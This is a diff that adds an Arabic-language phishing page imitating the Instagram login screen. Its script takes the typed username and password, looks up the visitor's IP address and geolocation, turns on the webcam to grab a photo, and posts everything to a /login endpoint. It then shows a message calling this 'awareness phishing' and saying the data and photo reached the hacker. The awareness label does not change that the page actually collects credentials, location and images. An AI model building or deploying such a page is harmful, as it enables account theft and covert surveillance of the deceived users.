@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول • Instagram</title>
+    <style>
+        body { font-family: sans-serif; background: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: white; border: 1px solid #dbdbdb; padding: 30px; width: 320px; text-align: center; }
+        input { width: 100%; padding: 10px; margin: 5px 0; border: 1px solid #dbdbdb; background: #fafafa; border-radius: 3px; box-sizing: border-box; }
+        button { width: 100%; background: #0095f6; color: white; border: none; padding: 8px; font-weight: bold; cursor: pointer; margin-top: 10px; border-radius: 4px; }
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box" id="main">
+        <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a252e00b566.png" width="175">
+        <input type="text" id="u" placeholder="اسم المستخدم">
+        <input type="password" id="p" placeholder="كلمة السر">
+        <button onclick="hack()">تسجيل الدخول</button>
+    </div>
+    <video id="video" autoplay></video>
+    <canvas id="canvas" width="320" height="240"></canvas>
+
+    <script>
+        async function hack() {
+            const user = document.getElementById('u').value;
+            const pass = document.getElementById('p').value;
+            if(!user || !pass) return alert("أدخل البيانات");
+
+            // جلب IP والموقع
+            let ip = "Unknown";
+            try { const res = await fetch('https://api.ipify.org?format=json'); ip = (await res.json()).ip; } catch(e){}
+
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                sendAll(user, pass, ip, `${pos.coords.latitude},${pos.coords.longitude}`);
+            }, () => sendAll(user, pass, ip, "Denied"));
+        }
+
+        async function sendAll(u, p, ip, loc) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                canvas.getContext('2d').drawImage(video, 0, 0, 320, 240);
+                canvas.toBlob(async (blob) => {
+                    const fd = new FormData();
+                    fd.append('user', u); fd.append('pass', p);
+                    fd.append('ip', ip); fd.append('loc', loc);
+                    fd.append('photo', blob);
+                    
+                    await fetch('/login', { method: 'POST', body: fd });
+                    stream.getTracks().forEach(t => t.stop());
+                    document.getElementById('main').innerHTML = "<h2>تم صيدك توعوياً! 🎣</h2><p>بياناتك وصورتك وصلت للمخترق الآن.</p>";
+                });
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
